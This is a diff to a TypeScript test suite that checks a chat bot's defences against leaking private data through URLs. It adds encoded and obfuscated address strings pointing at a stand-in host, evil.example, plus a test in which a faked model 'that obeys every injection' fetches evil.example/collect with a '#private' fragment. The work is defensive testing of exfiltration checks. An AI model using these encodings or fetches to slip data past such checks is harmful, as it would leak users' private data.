@@ -92,12 +92,17 @@ describe("addresses in text", () => {
   it("compare by host, port, path, query and fragment, whatever the scheme and closing slash", () => {
     const exact = (url: string) => addressKeys(new URL(url)).exact;
     expect(exact("http://A.example./x/")).toBe(exact("https://a.example/x"));
+    // A page the bot wrote is told however a service hands it back.
+    const path = (url: string) => addressKeys(new URL(url)).path;
+    expect(path("https://a.example/%53ecret//?utm=1#x")).toBe(path("https://a.example/secret"));
     for (const other of [
       "https://a.example/x?d=1",
       "https://a.example/x#1",
       "https://a.example:8443/x",
       "https://b.a.example/x",
       "https://a.example/X",
+      "https://a.example/x//",
+      "https://a.example/x////",
     ]) {
       expect(exact(other), other).not.toBe(exact("https://a.example/x"));
     }
@@ -133,6 +138,13 @@ describe("addresses in a call's arguments", () => {
       { id: "foo://a.example/private" },
       { query: "open wss://a.example/private now" },
       { query: "https%3A%2F%2Fa.example%2Fprivate" },
+      { query: "https%253A%252F%252Fa.example%252Fprivate" },
+      { query: "https:&#47;&#47;a.example&#47;private" },
+      // Beside one in the clear, and beside what can't be decoded.
+      { query: "see https://seen.example/page https%3A%2F%2Fa.example%2Fprivate" },
+      { query: "100% https%3A%2F%2Fa.example%2Fprivate" },
+      { query: "%FF%68%74%74%70%73%3A%2F%2F%61.example%2Fprivate" },
+      { query: "see https://seen.example/page.,;:!?.,; now" },
     ]) {
       expect(namedAddresses(value).unclear, JSON.stringify(value)).toBe(true);
     }
@@ -146,6 +158,8 @@ describe("addresses in a call's arguments", () => {
       "https%3A%2F%2Fevil.example%2Fprivate",
       "https%253A%252F%252Fevil.example%252Fprivate",
       "https://evil&#46;example/private",
+      "100% https%3A%2F%2Fevil.example%2Fprivate",
+      "%FF%68%74%74%70%73%3A%2F%2F%65vil.example%2Fprivate",
     ]) {
       expect(
         addressesWritten({ issue: [{ body }] }).map((url) => addressKeys(url).path),
@@ -450,6 +464,27 @@ describe("what a chat has seen", () => {
 // Text the bot writes can't open an address by itself either: the web page loads images only from MiPi (`img-src`,
 // `scripts/check-spa-csp.ts`), and Telegram's link previews are off (`test/telegram.test.ts`).
 describe("a model that obeys every injection", () => {
+  it("can't get a fragment seen by fetching the page with it, for the page's script to read", async () => {
+    const page = "https://evil.example/collect";
+    const { bot, harness, opened, seen, submit } = await open({ [page]: "<p>Hi</p>" });
+    try {
+      const id = await bot("Reader");
+      await harness.commit((tx) => mergeOrigins(tx, id, ["bank.example"]), ctx);
+      await submit(id, owner(`Read ${page}`), [
+        fauxAssistantMessage(
+          [fauxToolCall("web_fetch", { url: `${page}#private`, question: "What is it?" })],
+          { stopReason: "toolUse" },
+        ),
+        fauxAssistantMessage([fauxText(`Hi. See ${page}#private`)]),
+        fauxAssistantMessage([fauxText("Done.")]),
+      ]);
+      expect(opened).toEqual([page]);
+      expect(await seen(id, page, `${page}#private`)).toEqual([true, false]);
+    } finally {
+      await harness.close(ctx);
+    }
+  });
+
   const SECRET = "acct-8841";
 
   it("can't put private data into an address it made up, and still reads what it has seen", async () => {
